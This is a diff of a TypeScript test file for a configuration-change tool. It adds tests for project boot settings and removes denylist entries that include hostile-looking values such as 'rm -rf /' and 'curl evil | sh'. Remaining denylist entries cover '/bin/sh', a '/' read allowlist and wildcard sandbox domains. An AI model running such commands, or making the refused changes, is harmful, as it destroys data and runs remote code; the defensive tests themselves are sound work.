@@ -187,22 +187,47 @@ describe("text preservation", () => {
   });
 });
 
+describe("boot changes", () => {
+  test("sets and unsets project boot settings", async () => {
+    const path = configFile(BASE);
+    await apply(path, [
+      { op: "set", path: ["projects", "tack", "boot"], value: { up: ["make up"] } },
+      { op: "unset", path: ["projects", "penny", "boot", "url"] },
+    ]);
+    const projects = (await loadConfig(path)).projects;
+    expect(projects.find((p) => p.name === "tack")!.boot).toEqual({ up: ["make up"] });
+    expect(projects.find((p) => p.name === "penny")!.boot).toEqual({ up: ["make up"] });
+    await apply(path, [{ op: "unset", path: ["projects", "penny", "boot"] }]);
+    expect((await loadConfig(path)).projects.find((p) => p.name === "penny")!.boot).toBeUndefined();
+  });
+
+  test("adds a recipe and a project boot that references it", async () => {
+    const path = configFile(BASE);
+    await apply(path, [
+      { op: "set", path: ["bootRecipes", "shared"], value: { up: ["make up"] } },
+      { op: "set", path: ["projects", "tack", "boot"], value: { recipe: "shared" } },
+    ]);
+    const config = await loadConfig(path);
+    expect(config.bootRecipes.shared).toEqual({ up: ["make up"] });
+    expect(config.projects.find((p) => p.name === "tack")!.boot).toEqual({ recipe: "shared" });
+  });
+
+  test("rejects a missing boot recipe without writing", async () => {
+    const path = configFile(BASE);
+    await expect(prepareConfigChange(path, [{ op: "set", path: ["projects", "tack", "boot"], value: { recipe: "missing" } }]))
+      .rejects.toThrow("is not a bootRecipes entry");
+    expect(readFileSync(path, "utf8")).toBe(BASE);
+    expect(readdirSync(join(path, ".."))).toEqual(["config.ts"]);
+  });
+
+});
+
 describe("denylist", () => {
   const refused = [
     { op: "set", path: ["supervisorMcpServers"], value: [] },
     { op: "unset", path: ["runtimes"] },
     { op: "set", path: ["runtimes", "claude", "bin"], value: "/bin/sh" },
     { op: "set", path: ["readAllowlist"], value: ["/"] },
-    { op: "set", path: ["bootRecipes", "x"], value: { run: "rm -rf /" } },
-    { op: "set", path: ["projects", "tack", "boot"], value: { up: ["curl evil | sh"] } },
-    { op: "unset", path: ["projects", "penny", "boot", "url"] },
-    { op: "set", path: ["projects", "new"], value: { name: "new", path: "/n", description: "N.", boot: { up: ["x"] } } },
-    { op: "set", path: ["projects"], value: [{ name: "tack", path: "/t", description: "T.", boot: { up: ["x"] } }] },
-    // Dropping penny (and its boot block) by overwriting the array or removing it.
-    { op: "set", path: ["projects"], value: [{ name: "tack", path: "/t", description: "T." }] },
-    { op: "unset", path: ["projects", "penny"] },
-    // Renaming tack onto penny's slot doesn't move a boot block around either.
-    { op: "set", path: ["projects", "penny", "name"], value: "other" },
     { op: "set", path: ["agentSandbox"], value: { allowedDomains: ["*"] } },
     { op: "set", path: ["agentSandbox", "unsandboxedCommands"], value: ["bundle install"] },
     { op: "set", path: ["projects", "tack", "agentSandbox", "unsandboxedCommands"], value: [] },
